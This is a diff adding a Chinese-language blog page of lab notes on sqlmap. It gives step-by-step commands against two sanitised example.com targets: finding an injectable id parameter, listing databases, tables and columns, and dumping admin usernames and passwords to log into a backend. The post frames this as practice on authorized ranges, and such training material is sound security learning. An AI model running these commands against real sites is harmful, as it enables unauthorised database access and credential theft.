@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <title>sqlmap 实战：从爆库到管理员密码（靶场笔记） · Candy_K1s2es Blog</title>
+  <meta name="description" content="用 sqlmap 对着授权靶场走一遍完整流程：找注入点、爆当前库、爆表、爆列、dump 账号密码。">
+  <meta name="author" content="Candy_K1s2es">
+  <meta name="theme-color" content="#FBF3DD">
+  <link rel="canonical" href="https://candyk1s2es.github.io/2026/05/17/sqlmap-practice/">
+  <link rel="alternate" type="application/atom+xml" title="Candy_K1s2es Blog" href="/atom.xml">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Candy_K1s2es Blog">
+  <meta property="og:locale" content="zh_CN">
+  <meta property="og:title" content="sqlmap 实战：从爆库到管理员密码（靶场笔记） · Candy_K1s2es Blog">
+  <meta property="og:description" content="用 sqlmap 对着授权靶场走一遍完整流程：找注入点、爆当前库、爆表、爆列、dump 账号密码。">
+  <meta property="og:url" content="https://candyk1s2es.github.io/2026/05/17/sqlmap-practice/">
+  <meta property="og:image" content="https://candyk1s2es.github.io/img/bg.webp">
+  <meta property="article:published_time" content="2026-05-17T00:17:00.000Z">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="sqlmap 实战：从爆库到管理员密码（靶场笔记） · Candy_K1s2es Blog">
+  <meta name="twitter:description" content="用 sqlmap 对着授权靶场走一遍完整流程：找注入点、爆当前库、爆表、爆列、dump 账号密码。">
+  <meta name="twitter:image" content="https://candyk1s2es.github.io/img/bg.webp">
+  <link rel="stylesheet" href="/css/style.css">
+  <link rel="icon" href="/favicon.ico">
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body id="top" class="is-sub">
+  <div class="bg" aria-hidden="true">
+    <div class="bg__drift" id="bg-drift">
+      <picture>
+        
+        <img src="/img/bg-blur.webp" alt="" fetchpriority="high" decoding="async">
+      </picture>
+    </div>
+    <span class="bg__tint"></span>
+  </div>
+
+  <div class="cursor" id="cursor" aria-hidden="true">
+    <img class="cursor__arrow" src="/img/cursor-arrow.png" alt="">
+    <img class="cursor__sticker" src="/img/cursor-head.webp" alt="">
+  </div>
+
+  <div class="scroll-rail" id="scroll-rail" aria-hidden="true">
+    <span class="scroll-rail__bead" id="scroll-bead"></span>
+  </div>
+
+  <main class="stage">
+    
+<article class="article">
+  
+<a class="back-float back-float--article" href="/posts/" aria-label="返回上级" title="返回上级" data-back-history="true">
+  <svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M20 12H5M12 19l-7-7 7-7"/></svg>
+</a>
+
+  <div class="article__card">
+    
+<nav class="page-nav" aria-label="栏目导航">
+  
+    <a href="/posts/">全部文章</a>
+  
+    <a href="/archives/">归档</a>
+  
+    <a href="/categories/">分类</a>
+  
+    <a href="/about/">关于</a>
+  
+</nav>
+    <p class="eyebrow"><span class="eyebrow__dot"></span>NOTE</p>
+
+    <h1 class="article__title">sqlmap 实战：从爆库到管理员密码（靶场笔记）</h1>
+
+    <div class="article__meta">
+      <img class="article__avatar" src="/img/avatar-candy.webp" width="34" height="34" decoding="async" alt="">
+      <span>Candy_K1s2es</span>
+      <i>·</i>
+      <time datetime="2026-05-17T00:17:00.000Z">2026-05-17</time>
+      <i>·</i><a href="/categories/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">渗透测试</a>
+      <i>·</i><span>网络安全 · SQL注入 · sqlmap</span>
+      <i>·</i>
+      <span>4 分钟</span>
+    </div>
+
+    
+      <blockquote class="article__abstract">用 sqlmap 对着授权靶场走一遍完整流程：找注入点、爆当前库、爆表、爆列、dump 账号密码。</blockquote>
+    
+
+    <div class="article__content post__content">
+      <p>sqlmap 把手工注入里「判列数、猜表名」那些机械活自动化了。以下是两个授权靶场里的完整命令记录（靶场地址已脱敏）。</p>
+<h2 id="使用前提"><a href="#使用前提" class="headerlink" title="使用前提"></a>使用前提</h2><ol>
+<li>只在<strong>有授权的靶场或自己的环境</strong>中使用；</li>
+<li>装好 Python 环境，命令行进入 sqlmap 目录：<pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target.example.com/page.php?id=1"</span> --current-db</code></pre></li>
+</ol>
+<h2 id="第一例：CMS-后台表"><a href="#第一例：CMS-后台表" class="headerlink" title="第一例：CMS 后台表"></a>第一例：CMS 后台表</h2><h3 id="1-找注入点"><a href="#1-找注入点" class="headerlink" title="1. 找注入点"></a>1. 找注入点</h3><p>打开靶场首页，随便点一个页面，看地址栏有没有 <code>id=1</code> 这样的参数——这类参数是重点怀疑对象。</p>
+<h3 id="2-爆当前数据库名"><a href="#2-爆当前数据库名" class="headerlink" title="2. 爆当前数据库名"></a>2. 爆当前数据库名</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-a.example.com/article.php?id=1"</span> --current-db</code></pre>
+
+<p>结果：数据库名为 <code>cms</code>。</p>
+<h3 id="3-爆表名"><a href="#3-爆表名" class="headerlink" title="3. 爆表名"></a>3. 爆表名</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-a.example.com/article.php?id=1"</span> <span class="token parameter variable">-D</span> cms <span class="token parameter variable">--tables</span></code></pre>
+
+<h3 id="4-爆列名"><a href="#4-爆列名" class="headerlink" title="4. 爆列名"></a>4. 爆列名</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-a.example.com/article.php?id=1"</span> <span class="token parameter variable">-D</span> cms <span class="token parameter variable">-T</span> admin_cms <span class="token parameter variable">--columns</span></code></pre>
+
+<p>爆出 <code>admin_cms</code> 表的几个字段。</p>
+<h3 id="5-读取用户名和密码"><a href="#5-读取用户名和密码" class="headerlink" title="5. 读取用户名和密码"></a>5. 读取用户名和密码</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-a.example.com/article.php?id=1"</span> <span class="token parameter variable">-D</span> cms <span class="token parameter variable">-T</span> admin_cms <span class="token parameter variable">-C</span> password,username <span class="token parameter variable">--dump</span></code></pre>
+
+<p>得到账号密码，拿去后台登录即可完成复现。</p>
+<h2 id="第二例：带参数的文章详情页"><a href="#第二例：带参数的文章详情页" class="headerlink" title="第二例：带参数的文章详情页"></a>第二例：带参数的文章详情页</h2><h3 id="1-找注入点-1"><a href="#1-找注入点-1" class="headerlink" title="1. 找注入点"></a>1. 找注入点</h3><p>首页点开一篇新闻，URL 形态类似：</p>
+<pre class="language-none"><code class="language-none">http:&#x2F;&#x2F;target-b.example.com&#x2F;index.php?c&#x3D;news&amp;a&#x3D;show&amp;id&#x3D;14</code></pre>
+
+<p><code>id=14</code> 是注入点。</p>
+<h3 id="2-爆库名"><a href="#2-爆库名" class="headerlink" title="2. 爆库名"></a>2. 爆库名</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-b.example.com/index.php?c=news&amp;a=show&amp;id=14"</span> --current-db</code></pre>
+
+<p>库名为 <code>news_db</code>。</p>
+<h3 id="3-爆表名-1"><a href="#3-爆表名-1" class="headerlink" title="3. 爆表名"></a>3. 爆表名</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-b.example.com/index.php?c=news&amp;a=show&amp;id=14"</span> <span class="token parameter variable">-D</span> news_db <span class="token parameter variable">--tables</span></code></pre>
+
+<p>表很多，选一个名字最像管理员的：<code>admin_user</code>。</p>
+<h3 id="4-爆列名-1"><a href="#4-爆列名-1" class="headerlink" title="4. 爆列名"></a>4. 爆列名</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-b.example.com/index.php?c=news&amp;a=show&amp;id=14"</span> <span class="token parameter variable">-D</span> news_db <span class="token parameter variable">-T</span> admin_user <span class="token parameter variable">--columns</span></code></pre>
+
+<h3 id="5-爆数据"><a href="#5-爆数据" class="headerlink" title="5. 爆数据"></a>5. 爆数据</h3><pre class="language-bash" data-language="bash"><code class="language-bash">python sqlmap.py <span class="token parameter variable">-u</span> <span class="token string">"http://target-b.example.com/index.php?c=news&amp;a=show&amp;id=14"</span> <span class="token parameter variable">-D</span> news_db <span class="token parameter variable">-T</span> admin_user <span class="token parameter variable">-C</span> password,username <span class="token parameter variable">--dump</span></code></pre>
+
+<p>管理员账号密码到手，复现完成。</p>
+<h2 id="常用参数速查"><a href="#常用参数速查" class="headerlink" title="常用参数速查"></a>常用参数速查</h2><div class="table-wrap"><table>
+<thead>
+<tr>
+<th>参数</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>-u</code></td>
+<td>指定目标 URL</td>
+</tr>
+<tr>
+<td><code>--current-db</code></td>
+<td>当前数据库</td>
+</tr>
+<tr>
+<td><code>-D 库名 --tables</code></td>
+<td>列出表</td>
+</tr>
+<tr>
+<td><code>-T 表名 --columns</code></td>
+<td>列出列</td>
+</tr>
+<tr>
+<td><code>-C 列1,列2 --dump</code></td>
+<td>导出数据</td>
+</tr>
+<tr>
+<td><code>--dbs</code></td>
+<td>列出所有数据库</td>
+</tr>
+</tbody></table></div>
+<h2 id="小结"><a href="#小结" class="headerlink" title="小结"></a>小结</h2><p><code>--current-db</code> → <code>-D</code> → <code>--tables</code> → <code>-T</code> → <code>--columns</code> → <code>-C</code> → <code>--dump</code>，这条链就是 sqlmap 的「爆库五连」。</p>
+
+    </div>
+
+    
+      <div class="article__tags">
+        <a href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a><a href="/tags/SQL%E6%B3%A8%E5%85%A5/">SQL注入</a><a href="/tags/sqlmap/">sqlmap</a>
+      </div>
+    
+
+    <footer class="article__foot">
+      <a class="article__nav" href="/2026/06/03/python-string-slicing/">← Python 字符串切片：a[0:5] 背后的规则</a>
+      <a class="article__nav article__nav--next" href="/2026/05/04/java-generics-hashmap-key/">Java 泛型入门与 HashMap 的键 →</a>
+    </footer>
+
+    
+<footer id="site-foot" class="site-foot" aria-label="页脚">
+  
+  <div class="site-foot__main">
+    <div class="site-foot__brand">
+      <p class="site-foot__name"><span class="brand__dot"></span>Candy_K1s2es Blog</p>
+      <p class="site-foot__tagline">写代码，也写点别的。</p>
+    </div>
+    <nav class="site-foot__col" aria-label="页脚导航">
+      <span class="site-foot__label">INDEX</span>
+      <div class="site-foot__links">
+        
+        <a class="site-foot__link" href="/posts/">全部文章</a>
+        
+        <a class="site-foot__link" href="/archives/">归档</a>
+        
+        <a class="site-foot__link" href="/categories/">分类</a>
+        
+        <a class="site-foot__link" href="/about/">关于</a>
+        
+      </div>
+    </nav>
+    <nav class="site-foot__col" aria-label="其他链接">
+      <span class="site-foot__label">ELSEWHERE</span>
+      <div class="site-foot__links">
+        <a class="site-foot__link" href="https://github.com/CandyK1s2es" target=&#34;_blank&#34; rel=&#34;noopener&#34;>GitHub <span class="site-foot__ext">↗</span></a>
+        <a class="site-foot__link" href="/atom.xml" type="application/atom+xml">RSS</a>
+      </div>
+    </nav>
+  </div>
+  
+  <div class="site-foot__base">
+    <span class="site-foot__copy">© 2026 Candy_K1s2es</span>
+    <span class="site-foot__made">Made with Hexo · 纸与墨</span>
+    <a class="site-foot__top" href="#top" data-top>回到顶部
+      <svg viewBox="0 0 24 24" width="12" height="12" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 19V5M6 11l6-6 6 6"/></svg>
+    </a>
+  </div>
+</footer>
+
+  </div>
+
+  <aside class="toc" id="toc" hidden>
+    <p class="toc__title">目录</p>
+    <ul class="toc__list" id="toc-list"></ul>
+  </aside>
+</article>
+
+  </main>
+
+  <button class="to-top" type="button" aria-label="回到顶部">
+    <svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 19V5M6 11l6-6 6 6"/></svg>
+  </button>
+
+  <script src="/js/main.js"></script>
+</body>
+</html>
